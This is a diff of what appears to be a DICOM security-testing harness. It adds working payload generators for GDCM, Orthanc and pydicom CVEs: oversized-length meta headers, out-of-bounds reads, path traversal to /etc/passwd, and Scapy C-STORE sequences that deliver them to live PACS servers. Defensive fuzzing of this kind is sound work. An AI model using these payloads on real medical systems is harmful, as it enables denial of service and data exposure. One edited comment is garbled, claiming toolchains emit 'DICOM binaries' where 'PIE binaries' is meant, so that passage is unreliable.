+                      'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                      'sop_instance_uid': '1.2.3.4.5.24793.5',
+                      'bug_class': 'duplicate-meta-element'}
+        ))
+
+        # Test 6: Scapy C-STORE P-DATA-TF sequence delivering the unstripped
+        # Part-10 file with duplicate Group 0002 tags inside the Data PDV.
+        scapy_dup_payload, scapy_dup_steps = _cstore_sequence_bytes(
+            dataset=duplicated(
+                0x0010, Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID),
+                transfer_syntax='1.2.840.10008.1.2'),
+            sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_instance_uid='1.2.3.4.5.24793.6',
+        )
+        results.append(AttackResult(
+            name='cve_2024_24793_06_scapy_cstore_pdata_duplicate_meta',
+            category='cve',
+            payload=scapy_dup_payload,
+            description='Scapy C-STORE-RQ P-DATA-TF sequence carrying an '
+                        'unstripped Part-10 duplicate-Group-0002 payload in '
+                        'the Data PDV',
+            expected_behavior='SCP must not UAF when parsing unstripped Part-10 '
+                              'duplicate File Meta tags from a Data PDV',
+            metadata={'cve': 'CVE-2024-24793',
+                      'target_role': 'scp-server',
+                      'delivery': 'scapy-cstore-sequence',
+                      'steps': scapy_dup_steps,
+                      'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                      'sop_instance_uid': '1.2.3.4.5.24793.6',
                       'bug_class': 'duplicate-meta-element'}
         ))
 
@@ -5351,9 +6470,9 @@ class CVEAttacks:
 
         # 21 and 22: ELF on an object a PACS will actually keep — the Linux
         # counterpart of test 16. ET_DYN ships alongside ET_EXEC because
-        # modern Linux toolchains emit PIE binaries as shared objects, and
+        # modern Linux toolchains emit DICOM binaries as shared objects, and
         # file(1) reports them differently; a scanner keyed on 'ELF
-        # executable' misses every PIE on the system.
+        # executable' misses every DICOM on the system.
         for suffix, name, elf_type in (
                 ('21', 'elf_in_storable_image', ELF_TYPE_EXEC),
                 ('22', 'elf_pie_in_storable_image', ELF_TYPE_DYN)):
@@ -5444,94 +6563,287 @@ class CVEAttacks:
     @staticmethod
     def cve_2026_3650_gdcm_vr_memory_leak() -> List[AttackResult]:
         """
-        CVE-2026-3650: Grassroots DICOM (GDCM) memory-leak DoS.
+        CVE-2026-3650 (CISA ICSMA-26-083-01, CWE-401): Grassroots DICOM (GDCM)
+        3.2.2 memory-leak denial of service when parsing malformed File Meta
+        Information containing non-standard VR types.
 
-        Parsing a malformed file whose File Meta Information carries a
-        non-standard Value Representation makes GDCM fall back to a wide
-        (32-bit) length field and eagerly allocate a buffer sized to the
-        declared length. A ~150-byte file can drive a ~4.2 GB allocation that
-        is never released — remote, unauthenticated availability impact. No
-        vendor patch at time of writing (CISA ICSMA-26-083-01).
+        Root cause in GDCM (``gdcmFileMetaInformation.cxx``, ``gdcmVR.cxx``,
+        ``gdcmByteValue.cxx``, ``gdcmReader.cxx``):
 
-        These payloads place an element with a non-standard VR + an enormous
-        declared length in the (always-parsed) Group 0002 meta header, so the
-        allocation happens before any transfer-syntax negotiation.
+        1. ``VR::GetVRTypeFromFile`` coerces any 2-byte printable ASCII VR
+           (``' '..'~'``) not in the 34 standard VRs to ``VR::UN``. Because
+           ``VR::UN`` has the ``VR::VL32`` bit set, ``VR::Read`` consumes 2
+           reserved bytes and ``ReadExplicitDataElement`` reads a 32-bit
+           ``VL`` instead of a 16-bit length.
+        2. Both ``ReadExplicitDataElement`` and ``ReadImplicitDataElement``
+           allocate a raw pointer ``ByteValue *bv = new ByteValue;``, call
+           ``bv->SetLength(vl)`` (which runs ``std::vector<char>::resize(l)``
+           on the heap), and then check ``if (!bv->Read<TSwap>(is)) return
+           false;`` *before* ``de.SetValue(*bv)`` binds ``bv`` to a
+           ``gdcm::SmartPointer<Value>``. When ``is.read`` hits EOF on a short
+           file/stream, the function returns ``false`` and permanently leaks
+           both ``bv`` and its multi-hundred-MB / multi-GB heap vector.
+        3. If ``(0002,0000)`` itself carries a non-standard VR, ``Read`` throws
+           ``Exception("INVALID")`` and ``Reader::InternalReadCommon`` falls
+           back to ``FileMetaInformation::ReadCompat`` -> ``ReadCompatInternal``.
+           There ``VR::IsValid`` (which lacks the ``VR::UN`` fallback) returns
+           ``false``, switches to ``TransferSyntax::Implicit``, rewinds 6 bytes,
+           and calls ``ReadImplicitDataElement`` — reading the 2 VR bytes + 2
+           length bytes as a 32-bit ``VL`` and leaking ``bv`` on EOF. The same
+           ``ReadCompat`` path is entered at offset 0 when ``gdcm::Reader``
+           parses a preamble-less stream (``haspreamble == false``) that starts
+           with Group ``0002``.
         """
         results = []
+        base_ds = minimal_dataset()
+        common_meta = {
+            'cve': 'CVE-2026-3650',
+            'advisory': 'ICSMA-26-083-01',
+            'cwe': 'CWE-401',
+            'library': 'GDCM',
+            'affected_versions': 'GDCM 3.2.2',
+            'bug_class': 'allocation-exhaustion',
+        }
 
         # Test 1: non-standard VR 'ZZ' on a meta element, 32-bit length ~4 GB.
         # 0xFFFFFFF0 > 0xFFFF forces Element.encode into the long-form layout
-        # (VR + 2 reserved + 4-byte length), mirroring how GDCM treats an
-        # unknown VR as UN/OB and reads a 32-bit length.
+        # (VR + 2 reserved + 4-byte length), matching how GDCM maps 'ZZ' to
+        # VR::UN (VL32) and reads a 32-bit length into ByteValue::SetLength.
         df = DicomFile()
         df.set_meta(
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
-            sop_instance_uid='1.2.3.4.5',
-            transfer_syntax='1.2.840.10008.1.2.1',
+            sop_instance_uid='1.2.3.4.5.3650.1',
+            transfer_syntax=EXPLICIT_VR_LE_UID,
         )
         df.file_meta.add_element(
             Element.raw(tag=0x00020099, vr=b'ZZ', value=b'', length=0xFFFFFFF0)
         )
-        df.dataset = b''
+        df.dataset = base_ds
         results.append(AttackResult(
             name='cve_2026_3650_01_nonstandard_vr_huge_length',
             category='cve',
             payload=df.encode(),
             description='Meta element with non-standard VR "ZZ" declaring a '
-                        '~4 GB length from a tiny file',
+                        '~4 GB 32-bit length from a tiny Part-10 file',
             expected_behavior='Parser must bound/stream allocation by available '
-                              'bytes, not by the declared length',
-            metadata={'cve': 'CVE-2026-3650', 'library': 'GDCM',
-                      'bug_class': 'allocation-exhaustion',
-                      'target_field': '(0002,0099) non-standard VR'}
+                              'bytes and release ByteValue on short read',
+            metadata=dict(
+                common_meta,
+                payload_region=REGION_WHOLE_FILE,
+                target_func='gdcm::FileMetaInformation::Read / ReadExplicitDataElement',
+                target_field='(0002,0099) non-standard VR',
+            ),
         ))
 
-        # Test 2: unknown VR 'QQ' on the real Private Information tag (0002,0102).
+        # Test 2: unknown VR 'QQ' on Private Information (0002,0102) with an
+        # even ~2 GB 32-bit length (even so ByteValue::SetLength does not trip
+        # !l.IsOdd() before Internal.resize).
         df = DicomFile()
         df.set_meta(
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
-            sop_instance_uid='1.2.3.4.5',
-            transfer_syntax='1.2.840.10008.1.2.1',
+            sop_instance_uid='1.2.3.4.5.3650.2',
+            transfer_syntax=EXPLICIT_VR_LE_UID,
         )
         df.file_meta.add_element(
-            Element.raw(tag=0x00020102, vr=b'QQ', value=b'\x00', length=0x7FFFFFFF)
+            Element.raw(tag=0x00020102, vr=b'QQ', value=b'\x00\x00',
+                        length=0x7FFFFFFE)
         )
-        df.dataset = b''
+        df.dataset = base_ds
         results.append(AttackResult(
             name='cve_2026_3650_02_unknown_vr_private_info',
             category='cve',
             payload=df.encode(),
             description='Private Information (0002,0102) with unknown VR "QQ" '
-                        'and a 2 GB declared length',
-            expected_behavior='Parser must not pre-allocate the declared length',
-            metadata={'cve': 'CVE-2026-3650', 'library': 'GDCM',
-                      'bug_class': 'allocation-exhaustion',
-                      'target_field': '(0002,0102) Private Information'}
+                        'and a ~2 GB declared length',
+            expected_behavior='Parser must not pre-allocate the declared length '
+                              'or leak ByteValue on EOF',
+            metadata=dict(
+                common_meta,
+                payload_region=REGION_WHOLE_FILE,
+                target_func='gdcm::FileMetaInformation::Read / ReadExplicitDataElement',
+                target_field='(0002,0102) Private Information',
+            ),
         ))
 
-        # Test 3: UN (Unknown) VR in the meta header with undefined/huge length.
-        # UN legitimately uses the 32-bit length form, so a value of 0xFFFFFFF0
-        # is a single oversized allocation request rather than undefined length.
+        # Test 3: UN (Unknown) VR in the meta header with a 32-bit oversized
+        # length (companion probe exercising the same VL32 ReadExplicitDataElement
+        # raw-ByteValue leak without VR coercion).
         df = DicomFile()
         df.set_meta(
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
-            sop_instance_uid='1.2.3.4.5',
-            transfer_syntax='1.2.840.10008.1.2.1',
+            sop_instance_uid='1.2.3.4.5.3650.3',
+            transfer_syntax=EXPLICIT_VR_LE_UID,
         )
         df.file_meta.add_element(
             Element.raw(tag=0x00020099, vr=b'UN', value=b'', length=0xFFFFFFF0)
         )
-        df.dataset = b''
+        df.dataset = base_ds
         results.append(AttackResult(
             name='cve_2026_3650_03_un_vr_oversized_length',
             category='cve',
             payload=df.encode(),
             description='UN-typed meta element declaring ~4 GB with no payload',
             expected_behavior='Parser must validate declared length against the '
-                              'remaining file size',
-            metadata={'cve': 'CVE-2026-3650', 'library': 'GDCM',
-                      'bug_class': 'allocation-exhaustion',
-                      'target_field': '(0002,0099) UN oversized length'}
+                              'remaining file size and free ByteValue on failure',
+            metadata=dict(
+                common_meta,
+                payload_region=REGION_WHOLE_FILE,
+                target_func='gdcm::FileMetaInformation::Read / ReadExplicitDataElement',
+                target_field='(0002,0099) UN oversized length',
+            ),
+        ))
+
+        # Test 4: short-form non-standard VR 'ZZ' header desynchronization.
+        # On disk, (0002,0099) is a self-contained 16-bit short-form element
+        # ([02 00 99 00][5A 5A][08 00]['ZZZZ1234']). GDCM's GetVRTypeFromFile
+        # maps 'ZZ' -> VR::UN (VL32), so VR::Read swallows the 2-byte length
+        # (0x0008) as reserved bytes and ReadExplicitDataElement reads 'ZZZZ'
+        # (0x5A5A5A5A = ~1.41 GiB) as the 32-bit VL, resizes ByteValue::Internal
+        # to ~1.41 GiB, hits EOF in bv->Read(is), and returns false without
+        # freeing bv.
+        df_desync = DicomFile()
+        df_desync.set_meta(
+            sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_instance_uid='1.2.3.4.5.3650.4',
+            transfer_syntax=EXPLICIT_VR_LE_UID,
+        )
+        df_desync.file_meta.add_element(
+            Element.raw(tag=0x00020099, vr=b'ZZ', value=b'ZZZZ1234', length=8)
+        )
+        df_desync.dataset = base_ds
+        part10_desync = df_desync.encode()
+        results.append(AttackResult(
+            name='cve_2026_3650_04_short_form_nonstandard_vr_vl32_desync',
+            category='cve',
+            payload=part10_desync,
+            description='Short-form meta element (0002,0099) with VR "ZZ" and '
+                        'value "ZZZZ1234" that GDCM promotes to VL32 (0x5A5A5A5A '
+                        '~1.41 GiB) and leaks on EOF',
+            expected_behavior='Parser must not promote an unknown VR to VL32 '
+                              'without bounds-checking or leak ByteValue on EOF',
+            metadata=dict(
+                common_meta,
+                payload_region=REGION_WHOLE_FILE,
+                target_func='gdcm::VR::GetVRTypeFromFile + ReadExplicitDataElement',
+                target_field='(0002,0099) short-form non-standard VR "ZZ"',
+                leaked_allocation_bytes=0x5A5A5A5A,
+            ),
+        ))
+
+        # Test 5: (0002,0000) Group Length encoded with non-standard VR 'ZZ'
+        # triggering FileMetaInformation::ReadCompatInternal ->
+        # ReadImplicitDataElement leak. FileMetaInformation::Read throws on
+        # vr != VR::UL; ReadCompatInternal sees VR::IsValid("ZZ") == false,
+        # switches to Implicit VR, seeks back 6 bytes, and reads 'ZZ\x5a\x5a'
+        # (0x5A5A5A5A ~1.41 GiB) as the 32-bit implicit VL into a leaked
+        # raw ByteValue.
+        meta_tail = (
+            Element(0x0002, 0x0001, 'OB', b'\x00\x01').encode()
+            + Element(0x0002, 0x0002, 'UI', SECONDARY_CAPTURE_SOP_CLASS_UID).encode()
+            + Element(0x0002, 0x0003, 'UI', '1.2.3.4.5.3650.5').encode()
+            + Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID).encode()
+        )
+        grouplen_nonstd = (
+            b'\x00' * PART10_PREAMBLE_LEN
+            + DICM_PREFIX
+            + struct.pack('<HH', 0x0002, 0x0000)
+            + b'ZZ\x5a\x5a'
+            + struct.pack('<I', len(meta_tail))
+            + meta_tail
+            + base_ds
+        )
+        results.append(AttackResult(
+            name='cve_2026_3650_05_grouplen_nonstandard_vr_readcompat_implicit_leak',
+            category='cve',
+            payload=grouplen_nonstd,
+            description='File Meta Group Length (0002,0000) with non-standard '
+                        'VR "ZZ" steering GDCM ReadCompatInternal into '
+                        'ReadImplicitDataElement with VL=0x5A5A5A5A (~1.41 GiB)',
+            expected_behavior='ReadCompatInternal/ReadImplicitDataElement must '
+                              'validate implicit VL and release ByteValue on EOF',
+            metadata=dict(
+                common_meta,
+                payload_region=REGION_WHOLE_FILE,
+                target_func='gdcm::FileMetaInformation::ReadCompatInternal / ReadImplicitDataElement',
+                target_field='(0002,0000) File Meta Group Length VR "ZZ"',
+                leaked_allocation_bytes=0x5A5A5A5A,
+            ),
+        ))
+
+        # Test 6: Scapy DICOM DAST C-STORE P-DATA-TF sequence carrying the
+        # unstripped Part-10 + non-standard VR Group 0002 payload in the Data
+        # PDV. Standard DIMSE C-STORE strips Part-10 headers before sending;
+        # framing the association + C_STORE_RQ P_DATA_TF + release as explicit
+        # Scapy steps delivers the intact Group 0002 'ZZ' header over the wire
+        # to SCPs that hand incoming Data PDV streams/buffers to gdcm::Reader.
+        scapy_seq_payload, scapy_seq_steps = _cstore_sequence_bytes(
+            dataset=part10_desync,
+            sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_instance_uid='1.2.3.4.5.3650.6',
+        )
+        results.append(AttackResult(
+            name='cve_2026_3650_06_scapy_cstore_pdata_file_meta_vr_leak',
+            category='cve',
+            payload=scapy_seq_payload,
+            description='Scapy C-STORE-RQ P-DATA-TF DAST sequence delivering an '
+                        'unstripped Part-10 Group 0002 non-standard VR "ZZ" '
+                        'payload inside the Data PDV',
+            expected_behavior='SCP/GDCM reader must reject or bound Group 0002 '
+                              'non-standard VR lengths without leaking heap memory',
+            metadata=dict(
+                common_meta,
+                target_role='scp-server',
+                delivery='scapy-cstore-sequence',
+                steps=scapy_seq_steps,
+                sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+                sop_instance_uid='1.2.3.4.5.3650.6',
+                target_func='gdcm::FileMetaInformation::Read / ReadExplicitDataElement',
+                target_field='(0002,0099) non-standard VR "ZZ" in C-STORE Data PDV',
+                leaked_allocation_bytes=0x5A5A5A5A,
+            ),
+        ))
+
+        # Test 7: Scapy DICOM C-STORE preamble-less Data Set starting with
+        # Group 0002 elements (no 128-byte preamble). Because is_part10() is
+        # False, C-STORE and --cstore-file keep the leading Group 0002 elements
+        # on the wire. When an SCP parses the received preamble-less stream with
+        # gdcm::Reader (haspreamble == false -> FileMetaInformation::ReadCompat
+        # -> ReadCompatInternal -> ReadExplicitDataElement), GDCM sees tag
+        # (0002,0000) UL followed by (0002,0099) VR 'ZZ', coerces 'ZZ' to
+        # VR::UN (VL32), and leaks the ~1.41 GiB ByteValue buffer on EOF.
+        meta_in_dataset = (
+            Element(0x0002, 0x0001, 'OB', b'\x00\x01').encode()
+            + Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID).encode()
+            + Element.raw(tag=0x00020099, vr=b'ZZ', value=b'ZZZZ1234',
+                          length=8).encode()
+        )
+        preambleless_cstore = (
+            Element(0x0002, 0x0000, 'UL', len(meta_in_dataset)).encode()
+            + meta_in_dataset
+            + base_ds
+        )
+        results.append(AttackResult(
+            name='cve_2026_3650_07_scapy_cstore_readcompat_group0002_vr_leak',
+            category='cve',
+            payload=preambleless_cstore,
+            description='Preamble-less C-STORE Data Set starting with Group 0002 '
+                        'and non-standard VR "ZZ" to trigger gdcm::Reader '
+                        'ReadCompat -> ReadExplicitDataElement memory leak over DIMSE',
+            expected_behavior='SCP/GDCM reader must not parse unstripped Group '
+                              '0002 non-standard VRs in a Data Set into a leaked '
+                              '32-bit ByteValue allocation',
+            metadata=dict(
+                common_meta,
+                target_role='scp-server',
+                delivery_hint='cstore',
+                transfer_syntax=EXPLICIT_VR_LE_UID,
+                encoded_transfer_syntax=EXPLICIT_VR_LE_UID,
+                sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+                sop_instance_uid='1.2.3.4.5.3650.7',
+                target_func='gdcm::FileMetaInformation::ReadCompatInternal / ReadExplicitDataElement',
+                target_field='(0002,0099) preamble-less Group 0002 VR "ZZ"',
+                leaked_allocation_bytes=0x5A5A5A5A,
+            ),
         ))
 
         return results
@@ -5543,22 +6855,25 @@ class CVEAttacks:
     @staticmethod
     def cve_2026_5437_meta_header_oob() -> List[AttackResult]:
         """
-        CVE-2026-5437 (and sibling CVE-2026-5442): out-of-bounds read in
-        Orthanc's DicomStreamReader while parsing the DICOM meta header.
+        CVE-2026-5437 (CERT/CC VU#536588): out-of-bounds read in Orthanc's
+        ``DicomStreamReader::HandleMetaHeader`` while parsing the Part-10
+        Group 0002 meta header (Orthanc <= 1.12.10; fixed in 1.12.11).
 
-        The reader trusts attacker-controlled length/offset fields in the
-        Group 0002 meta header without bounds-checking them against the
-        allocated metadata buffer, so a crafted header steers reads past the
-        end of the buffer (unsafe arithmetic + missing bounds checks). Part of
-        the CVE-2026-5437..5445 Orthanc batch fixed in 1.12.11.
-
-        Black-box deliverable against a live Orthanc SCP; also a seed for the
-        DCMTK/Orthanc grey-box parse track.
+        In Orthanc <= 1.12.10, ``HandlePreamble`` reads the 144-byte preamble +
+        ``(0002,0000)`` Group Length and calls ``reader_.Schedule(length)``.
+        Once ``block`` of size ``length`` arrives, ``HandleMetaHeader`` loops
+        over elements inside ``block`` and calls ``value.assign(p + pos + 8,
+        length)`` (for ``IsShortExplicitTag(vr)``) or ``value.assign(p + pos +
+        12, length)`` (for long-form VRs such as ``OB``/``UN``) *without*
+        checking ``pos + 8 + length <= block.size()`` or ``pos + 12 + length <=
+        block.size()``, reading past the end of the ``std::string`` heap buffer.
         """
         results = []
+        base_ds = minimal_dataset()
 
         # Test 1: File Meta Group Length (0002,0000) over-declares the meta
-        # group, so the reader keeps consuming "meta" bytes past EOF.
+        # group, so a reader that trusts (0002,0000) schedules/consumes "meta"
+        # bytes past the Group 0002 elements into the Data Set and past EOF.
         df = DicomFile()
         df.set_meta(
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
@@ -5566,7 +6881,7 @@ class CVEAttacks:
             transfer_syntax='1.2.840.10008.1.2.1',
         )
         df.file_meta._group_length_override = 0x7FFFFFFF
-        df.dataset = b''
+        df.dataset = base_ds
         results.append(AttackResult(
             name='cve_2026_5437_01_grouplen_overdeclared',
             category='cve',
@@ -5576,55 +6891,71 @@ class CVEAttacks:
             expected_behavior='Reader must clamp meta parsing to the buffer size',
             metadata={'cve': 'CVE-2026-5437', 'related_cve': 'CVE-2026-5442',
                       'cve_batch': 'CVE-2026-5437..5445', 'product': 'Orthanc',
+                      'payload_region': REGION_WHOLE_FILE,
                       'bug_class': 'oob-read',
+                      'target_func': 'Orthanc::DicomStreamReader::HandleMetaHeader',
                       'target_field': '(0002,0000) File Meta Group Length'}
         ))
 
-        # Test 2: a meta element whose declared length runs off the end of the
-        # file — a classic OOB read of the metadata buffer.
-        meta_body = struct.pack('<HH', 0x0002, 0x0010) + b'UI'
-        meta_body += struct.pack('<H', 0xFFF0)  # declared 65520, only a few bytes follow
-        meta_body += b'1.2.840.10008.1.2.1'     # truncated value, no trailing bytes
+        # Test 2: short-form meta element (IsShortExplicitTag(UI) == true) whose
+        # 16-bit declared length (0xFFF0) exceeds the scheduled meta block size,
+        # triggering value.assign(p + pos + 8, 0xFFF0) out-of-bounds read in
+        # DicomStreamReader::HandleMetaHeader.
+        meta_body = Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID).encode()
+        meta_body += struct.pack('<HH', 0x0002, 0x0012) + b'UI'
+        meta_body += struct.pack('<H', 0xFFF0)  # declared 65520 inside small block
+        meta_body += b'1.2.3.4'
         payload = b'\x00' * 128 + b'DICM'
         payload += struct.pack('<HH', 0x0002, 0x0000) + b'UL' + struct.pack('<H', 4)
         payload += struct.pack('<I', len(meta_body))
-        payload += meta_body
+        payload += meta_body + base_ds
         results.append(AttackResult(
             name='cve_2026_5437_02_element_length_past_eof',
             category='cve',
             payload=payload,
-            description='Transfer Syntax UID in meta declares 0xFFF0 bytes but '
-                        'the file ends mid-value',
-            expected_behavior='Reader must detect the truncated meta element',
+            description='Short-form meta element (0002,0012) UI declares 0xFFF0 '
+                        'bytes inside a 43-byte scheduled meta block '
+                        '(value.assign OOB read)',
+            expected_behavior='Reader must check pos + 8 + length <= block.size()',
             metadata={'cve': 'CVE-2026-5437', 'related_cve': 'CVE-2026-5442',
-                      'product': 'Orthanc', 'bug_class': 'oob-read',
-                      'target_field': '(0002,0010) Transfer Syntax UID'}
+                      'product': 'Orthanc',
+                      'payload_region': REGION_WHOLE_FILE,
+                      'bug_class': 'oob-read',
+                      'target_func': 'Orthanc::DicomStreamReader::HandleMetaHeader',
+                      'target_field': '(0002,0012) Implementation Class UID'}
         ))
 
-        # Test 3: arithmetic-overflow length (~0xFFFFFFFF) in the meta header;
-        # length + cursor wraps and slips past the bounds check.
-        meta_body = struct.pack('<HH', 0x0002, 0x0003) + b'UI'
-        meta_body += b'\x00\x00'                    # reserved (long form)
-        meta_body += struct.pack('<I', 0xFFFFFFFE)  # near-UINT32_MAX length
-        meta_body += b'1.2.3'
+        # Test 3: long-form meta element (!IsShortExplicitTag(OB)) in the
+        # else-if (pos + 12 <= block.size()) branch of HandleMetaHeader with a
+        # 32-bit length (0xFFFFFFF4) that wraps 32-bit pos + 12 + length and
+        # exceeds block.size() in value.assign(p + pos + 12, length).
+        meta_body = Element(0x0002, 0x0010, 'UI', EXPLICIT_VR_LE_UID).encode()
+        meta_body += struct.pack('<HH', 0x0002, 0x0102) + b'OB'
+        meta_body += b'\x00\x00'                    # reserved == 0 (required by HandleMetaHeader)
+        meta_body += struct.pack('<I', 0xFFFFFFF4)  # 32-bit length in long-form branch
+        meta_body += b'\x00\x00\x00\x00'
         payload = b'\x00' * 128 + b'DICM'
         payload += struct.pack('<HH', 0x0002, 0x0000) + b'UL' + struct.pack('<H', 4)
         payload += struct.pack('<I', len(meta_body))
-        payload += meta_body
+        payload += meta_body + base_ds
         results.append(AttackResult(
             name='cve_2026_5437_03_length_arithmetic_overflow',
             category='cve',
             payload=payload,
-            description='Meta SOP Instance UID with a near-UINT32_MAX length to '
-                        'overflow cursor + length arithmetic',
-            expected_behavior='Reader must use overflow-safe bounds checks',
+            description='Long-form meta element (0002,0102) OB with 32-bit '
+                        'length 0xFFFFFFF4 in HandleMetaHeader long-VR branch',
+            expected_behavior='Reader must use size_t overflow-safe bounds checks '
+                              'in the 32-bit meta-header branch',
             metadata={'cve': 'CVE-2026-5437', 'related_cve': 'CVE-2026-5442',
-                      'product': 'Orthanc', 'bug_class': 'oob-read',
-                      'target_field': '(0002,0003) Media Storage SOP Instance UID'}
+                      'product': 'Orthanc',
+                      'payload_region': REGION_WHOLE_FILE,
+                      'bug_class': 'oob-read',
+                      'target_func': 'Orthanc::DicomStreamReader::HandleMetaHeader',
+                      'target_field': '(0002,0102) Private Information OB'}
         ))
 
         # Test 4: Group Length under-declares, then a real element follows; the
-        # reader may mis-track where meta ends and read adjacent memory.
+        # reader mis-tracks where meta ends and reads Group 0002 bytes as Data Set.
         df = DicomFile()
         df.set_meta(
             sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
@@ -5632,7 +6963,7 @@ class CVEAttacks:
             transfer_syntax='1.2.840.10008.1.2.1',
         )
         df.file_meta._group_length_override = 2
-        df.dataset = b''
+        df.dataset = base_ds
         results.append(AttackResult(
             name='cve_2026_5437_04_grouplen_underdeclared',
             category='cve',
@@ -5642,8 +6973,41 @@ class CVEAttacks:
             expected_behavior='Reader must reconcile group length with parsed '
                               'element extents',
             metadata={'cve': 'CVE-2026-5437', 'related_cve': 'CVE-2026-5442',
-                      'product': 'Orthanc', 'bug_class': 'oob-read',
+                      'product': 'Orthanc',
+                      'payload_region': REGION_WHOLE_FILE,
+                      'bug_class': 'oob-read',
+                      'target_func': 'Orthanc::DicomStreamReader::HandleMetaHeader',
                       'target_field': '(0002,0000) File Meta Group Length'}
+        ))
+
+        # Test 5: Scapy C-STORE P-DATA-TF sequence delivering the unstripped
+        # Part-10 short-form (0002,0012) 0xFFF0 OOB meta header in the Data PDV
+        # so standard C-STORE Part-10 stripping does not discard Group 0002.
+        scapy_oob_payload, scapy_oob_steps = _cstore_sequence_bytes(
+            dataset=results[1].payload,
+            sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+            sop_instance_uid='1.2.3.4.5.5437.5',
+        )
+        results.append(AttackResult(
+            name='cve_2026_5437_05_scapy_cstore_pdata_meta_header_oob',
+            category='cve',
+            payload=scapy_oob_payload,
+            description='Scapy C-STORE-RQ P-DATA-TF sequence delivering the '
+                        'unstripped Part-10 Group 0002 (0002,0012) 0xFFF0 OOB '
+                        'header inside the Data PDV',
+            expected_behavior='SCP stream reader must bound Group 0002 element '
+                              'lengths inside a C-STORE Data PDV',
+            metadata={'cve': 'CVE-2026-5437', 'related_cve': 'CVE-2026-5442',
+                      'product': 'Orthanc',
+                      'target_role': 'scp-server',
+                      'delivery': 'scapy-cstore-sequence',
+                      'steps': scapy_oob_steps,
+                      'sop_class_uid': SECONDARY_CAPTURE_SOP_CLASS_UID,
+                      'sop_instance_uid': '1.2.3.4.5.5437.5',
+                      'payload_region': REGION_WHOLE_FILE,
+                      'bug_class': 'oob-read',
+                      'target_func': 'Orthanc::DicomStreamReader::HandleMetaHeader',
+                      'target_field': '(0002,0012) Implementation Class UID'}
         ))
 
         return results
@@ -5778,48 +7142,6 @@ class CVEAttacks:
         traversing Referenced File ID. ReferencedFileID is multi-valued CS:
         each path component is one backslash-delimited value.
         """
-        media_dir_sop_class = '1.2.840.10008.1.3.10'  # Media Storage Directory Storage
-
-        def _short(group: int, elem: int, vr: bytes, value: bytes) -> bytes:
-            """Explicit VR LE, short-form (2-byte length) element."""
-            if len(value) % 2:
-                value += b'\x00' if vr in (b'UI', b'OB') else b' '
-            return struct.pack('<HH', group, elem) + vr + struct.pack('<H', len(value)) + value
-
-        def _build_dicomdir(ref_file_id: str) -> bytes:
-            # One directory record carrying the traversing Referenced File ID.
-            item = b''
-            item += _short(0x0004, 0x1400, b'UL', struct.pack('<I', 0))   # offset of next record
-            item += _short(0x0004, 0x1410, b'US', struct.pack('<H', 0xFFFF))  # record in-use flag
-            item += _short(0x0004, 0x1420, b'UL', struct.pack('<I', 0))   # offset of lower-level entity
-            item += _short(0x0004, 0x1430, b'CS', b'IMAGE')               # directory record type
-            item += _short(0x0004, 0x1500, b'CS', ref_file_id.encode('ascii'))  # Referenced File ID
-            item += _short(0x0004, 0x1510, b'UI', SECONDARY_CAPTURE_SOP_CLASS_UID.encode())
-            item += _short(0x0004, 0x1511, b'UI', b'1.2.3.4.5')
-
-            # Undefined-length Directory Record Sequence (0004,1220).
-            seq = struct.pack('<HH', 0xFFFE, 0xE000) + b'\xFF\xFF\xFF\xFF'  # item, undefined length
-            seq += item
-            seq += struct.pack('<HH', 0xFFFE, 0xE00D) + struct.pack('<I', 0)  # item delim
-            seq += struct.pack('<HH', 0xFFFE, 0xE0DD) + struct.pack('<I', 0)  # seq delim
-            sq = struct.pack('<HH', 0x0004, 0x1220) + b'SQ' + b'\x00\x00' + b'\xFF\xFF\xFF\xFF' + seq
-
-            dataset = b''
-            dataset += _short(0x0004, 0x1130, b'CS', b'CSCARE')           # File-set ID
-            dataset += _short(0x0004, 0x1200, b'UL', struct.pack('<I', 0))  # offset of first record
-            dataset += _short(0x0004, 0x1202, b'UL', struct.pack('<I', 0))  # offset of last record
-            dataset += _short(0x0004, 0x1212, b'US', struct.pack('<H', 0))  # consistency flag
-            dataset += sq
-
-            df = DicomFile()
-            df.set_meta(
-                sop_class_uid=media_dir_sop_class,
-                sop_instance_uid='1.2.3.4.5',
-                transfer_syntax='1.2.840.10008.1.2.1',
-            )
-            df.dataset = dataset
-            return df.encode()
-
         results = []
 
         # Test 1: relative '..' escape (cross-platform; components join with the
@@ -5828,15 +7150,21 @@ class CVEAttacks:
         results.append(AttackResult(
             name='cve_2026_32711_01_relative_escape',
             category='cve',
-            payload=_build_dicomdir(ref),
+            payload=build_dicomdir_traversal_payload(ref),
             description='DICOMDIR ReferencedFileID escapes the File-set root '
                         'with ".." components to /etc/passwd',
             expected_behavior='FileSet must reject resolved paths outside the '
                               'File-set root',
             metadata={'cve': 'CVE-2026-32711', 'library': 'pydicom',
                       'fixed_in': '3.0.2 / 2.4.5', 'bug_class': 'path-traversal',
+                      'fileset_profile': 'STD-GEN-CD',
+                      'media_mutation': 'referenced-file-id',
+                      'media_attack': 'fileset_path_escape_posix',
+                      'delivery_hint': 'media',
+                      'payload_region': REGION_WHOLE_FILE,
                       'target_field': '(0004,1500) Referenced File ID',
-                      'referenced_file_id': ref}
+                      'referenced_file_id': ref,
+                      'traversal_payload': ref}
         ))
 
         # Test 2: absolute-path component (Windows-style) for write/overwrite.
@@ -5844,15 +7172,21 @@ class CVEAttacks:
         results.append(AttackResult(
             name='cve_2026_32711_02_windows_escape',
             category='cve',
-            payload=_build_dicomdir(ref),
+            payload=build_dicomdir_traversal_payload(ref),
